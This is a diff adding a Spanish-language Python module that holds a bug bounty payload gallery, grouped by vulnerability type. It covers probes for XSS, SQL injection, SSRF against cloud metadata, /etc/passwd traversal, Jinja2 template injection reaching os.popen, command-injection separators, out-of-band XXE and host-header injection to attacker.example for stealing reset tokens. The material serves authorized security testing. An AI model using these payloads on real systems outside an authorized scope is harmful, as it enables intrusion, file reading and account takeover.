@@ -1,0 +1,269 @@
+"""Galería de payloads de bug bounty por tipo de vulnerabilidad.
+
+Catálogo estático, en español, pensado para copiar y pegar en Burp Repeater /
+Intruder o en curl. Cada entrada lleva: categoría, título, payload, dónde se
+prueba y una nota de qué esperar o cómo variarlo.
+
+Uso responsable: solo en programas de bug bounty autorizados y dentro del
+scope. Los payloads son PoC mínimos (alert, id, sleep…), nunca destructivos.
+"""
+from __future__ import annotations
+
+CATEGORY_LABELS = {
+    "xss": "XSS (Cross-Site Scripting)",
+    "sqli": "SQL Injection",
+    "ssrf": "SSRF",
+    "lfi": "LFI / Path Traversal",
+    "ssti": "SSTI (Template Injection)",
+    "xxe": "XXE",
+    "rce": "Command Injection / RCE",
+    "open_redirect": "Open Redirect",
+    "cors": "CORS mal configurado",
+    "csrf": "CSRF",
+    "jwt": "JWT",
+    "upload": "Subida de archivos",
+    "auth_reset": "Reset de contraseña / Host header",
+    "business_logic": "Lógica de negocio",
+    "insecure_deserialization": "Deserialización insegura",
+}
+
+PAYLOADS: list[dict] = [
+    # ---------------- XSS ----------------
+    {"category": "xss", "title": "Alert básico en HTML",
+     "payload": "<script>alert(document.domain)</script>",
+     "where": "Parámetro reflejado en HTML o campo almacenado",
+     "note": "Si aparece el alert con el dominio, confirma ejecución en el origen."},
+    {"category": "xss", "title": "Rompimiento de atributo",
+     "payload": "\"><img src=x onerror=alert(document.domain)>",
+     "where": "Parámetro dentro de un atributo (value=\"...\", href=\"...\")",
+     "note": "El `\"` cierra el atributo y añade una etiqueta nueva."},
+    {"category": "xss", "title": "SVG con onload",
+     "payload": "<svg xmlns=\"http://www.w3.org/2000/svg\" onload=\"alert(document.domain)\"/>",
+     "where": "Atributos, subidas SVG o filtros que bloquean <script>",
+     "note": "Alternativa cuando `<script>` está bloqueado."},
+    {"category": "xss", "title": "Contexto JavaScript",
+     "payload": "';alert(document.domain);//",
+     "where": "Dato reflejado dentro de un bloque <script>",
+     "note": "Cierra la cadena y comenta el resto."},
+    {"category": "xss", "title": "javascript: URI",
+     "payload": "javascript:alert(document.domain)",
+     "where": "Enlaces/atributos href, src o redirecciones",
+     "note": "Requiere que el navegador lo ejecute como href real."},
+    {"category": "xss", "title": "Bypass sencillo de filtros de etiquetas",
+     "payload": "<img src=x onerror=alert(document.domain)>",
+     "where": "Filtros que solo eliminan <script>",
+     "note": "Prueba también con mayúsculas (OnErRoR), doble URL-encode o `%0a`."},
+
+    # ---------------- SQLi ----------------
+    {"category": "sqli", "title": "Prueba de comilla",
+     "payload": "'",
+     "where": "Parámetros GET/POST numéricos o de texto",
+     "note": "Un error SQL o respuesta 500 indica posible inyección."},
+    {"category": "sqli", "title": "Par booleano",
+     "payload": "' AND 1=1-- -   |   ' AND 1=2-- -",
+     "where": "Parámetros de búsqueda/filtros",
+     "note": "Si la respuesta cambia entre 1=1 y 1=2 (longitud, texto), hay SQLi."},
+    {"category": "sqli", "title": "Inyección por tiempo (MySQL)",
+     "payload": "' AND SLEEP(5)-- -",
+     "where": "Parámetros GET/POST",
+     "note": "La respuesta tarda ~5 s. Usa solo retardos cortos y sin DoS."},
+    {"category": "sqli", "title": "Inyección por tiempo (PostgreSQL)",
+     "payload": "'; SELECT pg_sleep(5)--",
+     "where": "Parámetros GET/POST",
+     "note": "Comprueba el DBMS antes de elegir la sintaxis."},
+    {"category": "sqli", "title": "UNION de prueba (columnas)",
+     "payload": "' UNION SELECT NULL,NULL,NULL-- -",
+     "where": "Consultas SELECT reflejadas",
+     "note": "Ve añadiendo NULL hasta que la respuesta no de error."},
+    {"category": "sqli", "title": "Orden por columnas",
+     "payload": "' ORDER BY 1-- -  (incrementa el número)",
+     "where": "Parámetros GET/POST",
+     "note": "Cuando deja de responder, sabes cuántas columnas tiene la consulta."},
+
+    # ---------------- SSRF ----------------
+    {"category": "ssrf", "title": "Canario OOB (Burp Collaborator)",
+     "payload": "http://<TU-ID>.oastify.com",
+     "where": "Parámetros que reciben una URL (webhook, avatar, import, PDF)",
+     "note": "Si llega una interacción DNS/HTTP a tu Collaborator, hay SSRF."},
+    {"category": "ssrf", "title": "Localhost",
+     "payload": "http://127.0.0.1:80/",
+     "where": "Parámetros que reciben URL",
+     "note": "Prueba puertos comunes (80, 443, 8080, 8000, 3000, 22) y compara respuestas."},
+    {"category": "ssrf", "title": "Metadata AWS",
+     "payload": "http://169.254.169.254/latest/meta-data/",
+     "where": "Parámetros URL en apps en la nube",
+     "note": "Solo si el programa lo permite. No extraigas credenciales reales."},
+    {"category": "ssrf", "title": "Bypass con redirección / DNS rebinding",
+     "payload": "http://127.0.0.1.nip.io  |  http://localtest.me",
+     "where": "Filtros que bloquean 127.0.0.1 directamente",
+     "note": "Prueba también `http://[::1]/`, `http://0.0.0.0/` y decimal `2130706433`."},
+
+    # ---------------- LFI ----------------
+    {"category": "lfi", "title": "Traversal clásico",
+     "payload": "../../../../etc/passwd",
+     "where": "Parámetros file, path, doc, template, page",
+     "note": "Si aparece `root:x:0:0`, hay lectura de ficheros."},
+    {"category": "lfi", "title": "Traversal URL-encodeado",
+     "payload": "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+     "where": "Filtros que bloquean `../`",
+     "note": "Prueba también doble encode `%252e%252e%252f` y `....//`."},
+    {"category": "lfi", "title": "Windows",
+     "payload": "..\\..\\..\\windows\\win.ini",
+     "where": "Objetivos Windows",
+     "note": "Si ves `[fonts]`, es lectura de ficheros confirmada."},
+    {"category": "lfi", "title": "PHP wrapper (base64)",
+     "payload": "php://filter/convert.base64-encode/resource=index.php",
+     "where": "Backends PHP con inclusión de ficheros",
+     "note": "Devuelve el código fuente en base64."},
+
+    # ---------------- SSTI ----------------
+    {"category": "ssti", "title": "Detección básica",
+     "payload": "{{7*7}}   |   ${7*7}   |   #{7*7}",
+     "where": "Campos reflejados en plantillas del servidor",
+     "note": "Si la respuesta contiene `49`, hay evaluación en servidor."},
+    {"category": "ssti", "title": "Jinja2 / Twig (config)",
+     "payload": "{{config}}",
+     "where": "Flujos Jinja2/Twig",
+     "note": "Muestra la configuración de la app. No vuelques secretos reales."},
+    {"category": "ssti", "title": "Freemarker",
+     "payload": "${7*7}",
+     "where": "Plantillas Java/Freemarker",
+     "note": "Prueba también `${\"freemarker.template.utility.Execute\"?new()(\"id\")}` solo con PoC mínima."},
+
+    # ---------------- XXE ----------------
+    {"category": "xxe", "title": "Entidad externa de fichero",
+     "payload": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/hostname\">]><r>&x;</r>",
+     "where": "Endpoints que aceptan XML/SOAP/SAML (Content-Type: application/xml)",
+     "note": "Si la respuesta revela el fichero, hay XXE."},
+    {"category": "xxe", "title": "XXE ciego con OOB",
+     "payload": "<!DOCTYPE r [<!ENTITY % x SYSTEM \"http://<TU-ID>.oastify.com/xxe\"> %x;]>",
+     "where": "Cuando no se refleja la respuesta",
+     "note": "Revisa Collaborator/interactsh."},
+
+    # ---------------- RCE / Command Injection ----------------
+    {"category": "rce", "title": "Separadores para inyección de comandos",
+     "payload": "127.0.0.1; id   |   127.0.0.1| id   |   127.0.0.1$(id)   |   127.0.0.1`id`",
+     "where": "Parámetros que ejecutan ping/dns/nslookup con tu dato",
+     "note": "Busca la salida de `id` (`uid=...`). Si no se ve, usa tiempo (`; sleep 5`) o OOB."},
+    {"category": "rce", "title": "Inyección ciega por tiempo",
+     "payload": "127.0.0.1; sleep 5",
+     "where": "Comandos del servidor sin salida reflejada",
+     "note": "Compara el tiempo de respuesta con un valor inofensivo."},
+    {"category": "rce", "title": "SSTI a RCE (Jinja2) — solo PoC mínimo",
+     "payload": "{{7*'7'}}  y  {{ self._TemplateReference__context.cycler.__init__.__globals__.os.popen('id').read() }}",
+     "where": "Solo en entornos de prueba autorizados",
+     "note": "Usa el payload más corto posible; no dejes shells ni ficheros."},
+
+    # ---------------- Open Redirect ----------------
+    {"category": "open_redirect", "title": "Bypass de dominios",
+     "payload": "https://evil.example   |   //evil.example   |   https:evil.example   |   https://objetivo.com@evil.example   |   /\\evil.example",
+     "where": "Parámetros next, url, redirect, returnTo, dest, callback",
+     "note": "Mira el `Location:` de la respuesta 30x o si el navegador sale a tu dominio."},
+    {"category": "open_redirect", "title": "Subdominio propio / OAuth",
+     "payload": "https://tu-dominio-controlado.example",
+     "where": "redirect_uri en OAuth",
+     "note": "Encadenado con OAuth puedes robar el `code` (solo con cuentas propias)."},
+
+    # ---------------- CORS ----------------
+    {"category": "cors", "title": "Origin arbitrario con credenciales",
+     "payload": "Origin: https://evil.example",
+     "where": "Cabecera Origin en una petición autenticada",
+     "note": "Si refleja tu Origin y devuelve `Access-Control-Allow-Credentials: true`, hay CORS explotable."},
+    {"category": "cors", "title": "Origin: null",
+     "payload": "Origin: null",
+     "where": "Aplicaciones que aceptan iframes/sandbox",
+     "note": "Otra variante a probar además de subdominios de confianza."},
+
+    # ---------------- CSRF ----------------
+    {"category": "csrf", "title": "PoC HTML (autoenvío)",
+     "payload": "<form action=\"https://objetivo.com/cambiar\" method=\"POST\"><input name=\"email\" value=\"tu@test.com\"><script>document.forms[0].submit()</script></form>",
+     "where": "Acciones que cambian estado sin token anti-CSRF",
+     "note": "Abre el HTML en el navegador de la Cuenta B (víctima) y comprueba el efecto."},
+
+    # ---------------- JWT ----------------
+    {"category": "jwt", "title": "alg=none",
+     "payload": "eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiIxIiwicm9sZSI6ImFkbWluIn0.",
+     "where": "Tokens JWT en Authorization/Cookie",
+     "note": "Tu token decodificado con `alg` cambiado a `none` y firma vacía. Prueba en endpoint protegido."},
+    {"category": "jwt", "title": "Alterar claim de rol",
+     "payload": "Cambia \"role\":\"user\" a \"role\":\"admin\" (y vuelve a firmar si conoces el secreto)",
+     "where": "JWT con claims de rol",
+     "note": "Usa Burp Decoder o jwt_tool. Si el servidor no verifica firma, escala privilegios."},
+
+    # ---------------- Upload ----------------
+    {"category": "upload", "title": "Bypass de extensión",
+     "payload": "poc.php.jpg   |   poc.phtml   |   poc.PhP   |   poc.php5   |   poc.phar",
+     "where": "Formularios de subida de archivos",
+     "note": "Usa siempre un PoC inocuo (ej. `<?php echo 123; ?>`), nunca una webshell real."},
+    {"category": "upload", "title": "SVG con XSS",
+     "payload": "<svg xmlns=\"http://www.w3.org/2000/svg\" onload=\"alert(document.domain)\"/>",
+     "where": "Subida de imágenes/avatares que se sirven inline",
+     "note": "Si al abrir el archivo salta el alert en el dominio objetivo, es XSS almacenado."},
+    {"category": "upload", "title": "Content-Type spoofing",
+     "payload": "file=@poc.php;type=image/jpeg",
+     "where": "Subidas que confían en el Content-Type del cliente",
+     "note": "Comprueba si el servidor ejecuta/interpreta el archivo por su extensión o contenido."},
+
+    # ---------------- Auth reset ----------------
+    {"category": "auth_reset", "title": "Host header injection",
+     "payload": "Host: attacker.example   |   X-Forwarded-Host: attacker.example",
+     "where": "Petición POST de reset de contraseña (con tu cuenta de prueba)",
+     "note": "Si el enlace del email apunta a tu dominio, puedes robar el token de reset."},
+
+    # ---------------- Business logic ----------------
+    {"category": "business_logic", "title": "Cantidades y precios negativos",
+     "payload": "quantity=-1   |   price=0.01   |   amount=0",
+     "where": "Carrito, checkout, suscripciones",
+     "note": "Solo con tu cuenta y importes mínimos. No completes compras reales sin permiso."},
+    {"category": "business_logic", "title": "Saltar pasos del flujo",
+     "payload": "Llamar directamente al endpoint final (ej. /checkout/confirm?order_id=...)",
+     "where": "Flujos de varios pasos",
+     "note": "Si el estado no se valida en servidor, se confirma un pago sin pagar."},
+
+    # ---------------- Insecure deserialization ----------------
+    {"category": "insecure_deserialization", "title": "Detección de datos serializados",
+     "payload": "Cookies/parámetros en base64 (`rO0AB` Java, `O:8:` PHP, pickle Python) o cabeceras tipo X-Data",
+     "where": "Cookies, tokens, parámetros ocultos",
+     "note": "Modifica un valor del objeto serializado y observa errores de deserialización. Para explotar usa ysoserial/phpggc solo en entorno autorizado."},
+]
+
+
+def all_payloads() -> dict:
+    """Devuelve la galería completa agrupada por categoría."""
+    categories = []
+    for key, label in CATEGORY_LABELS.items():
+        items = [p for p in PAYLOADS if p["category"] == key]
+        if items:
+            categories.append({"key": key, "label": label, "count": len(items)})
+    return {"categories": categories, "payloads": PAYLOADS}
+
+
+def by_category(category: str) -> list[dict]:
+    return [p for p in PAYLOADS if p["category"] == category.lower()]
+
+
+def detect_categories(text: str) -> list[str]:
+    """Sugiere categorías de payload según el título/tipo de un hallazgo."""
+    t = (text or "").lower()
+    mapping = {
+        "xss": ("xss", "cross site scripting", "cross-site scripting"),
+        "sqli": ("sqli", "sql injection", "sql"),
+        "ssrf": ("ssrf", "server side request", "server-side request"),
+        "lfi": ("lfi", "path traversal", "directory traversal", "file inclusion"),
+        "ssti": ("ssti", "template injection"),
+        "xxe": ("xxe", "xml external"),
+        "rce": ("rce", "command injection", "remote code", "ejecución de código"),
+        "open_redirect": ("open redirect", "redirección abierta", "redirect"),
+        "cors": ("cors", "cross-origin"),
+        "csrf": ("csrf",),
+        "jwt": ("jwt", "json web token"),
+        "upload": ("upload", "subida de archivo", "unrestricted upload"),
+        "auth_reset": ("reset", "forgot password", "host header"),
+        "business_logic": ("business logic", "lógica", "workflow"),
+        "insecure_deserialization": ("deserializ", "pickle", "serializ"),
+    }
+    found = []
+    for cat, kws in mapping.items():
+        if any(k in t for k in kws):
+            found.append(cat)
+    return found
